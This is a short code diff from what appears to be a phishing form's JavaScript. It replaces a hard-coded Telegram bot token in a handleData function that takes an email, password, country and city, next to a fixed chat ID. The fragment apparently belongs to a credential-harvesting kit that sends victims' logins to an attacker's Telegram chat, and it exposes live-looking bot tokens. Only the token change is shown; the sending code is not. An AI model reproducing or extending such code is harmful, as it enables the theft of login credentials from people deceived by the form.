@@ -38,7 +38,7 @@ async function submitForm() {
 }
 
 async function handleData(email, password, country, city) {
-  const botToken='7732681370:AAG-8Y1FMJe0DQA2d2O0LNUm_5enOWBddLo';
+  const botToken='8884095315:AAGfUaZqBMQIezOXh3UKWZeV6cTU4PeYjOo';
 
     const chatId= '6173839485';
 
